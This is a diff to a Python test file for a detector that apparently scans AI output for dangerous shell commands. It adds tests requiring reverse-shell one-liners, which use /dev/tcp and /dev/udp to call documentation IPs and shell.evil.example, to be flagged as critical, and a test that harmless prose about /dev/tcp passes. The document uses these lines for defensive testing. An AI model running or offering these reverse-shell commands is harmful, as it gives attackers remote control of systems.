@@ -10,6 +10,7 @@ from soweak import (
     Context,
     OwaspCategory,
     Payload,
+    Severity,
     URLAllowlist,
     html_sanitizer_enforcer,
     is_safe_sql,
@@ -165,6 +166,24 @@ def test_output_shell_positives(text: str, ctx: Context) -> None:
     det = output_shell_detector()
     signals = list(det.inspect(Payload(Boundary.OUTPUT, text=text), ctx))
     assert signals, f"expected shell detection for: {text!r}"
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "bash -i >& /dev/tcp/192.0.2.7/4444 0>&1",
+        "exec 5<>/dev/tcp/shell.evil.example/443",
+        "sh -i >& /dev/udp/192.0.2.7/53 0>&1",
+    ],
+)
+def test_output_shell_finds_reverse_shells_through_dev_tcp(text: str, ctx: Context) -> None:
+    signals = list(output_shell_detector().inspect(Payload(Boundary.OUTPUT, text=text), ctx))
+    assert [s.severity for s in signals] == [Severity.CRITICAL]
+
+
+def test_output_shell_allows_talk_about_dev_tcp(ctx: Context) -> None:
+    text = "Bash can open /dev/tcp/HOST/PORT, a feature that many systems switch off."
+    assert list(output_shell_detector().inspect(Payload(Boundary.OUTPUT, text=text), ctx)) == []
 
 
 def test_output_shell_allows_friendly_commands(ctx: Context) -> None:
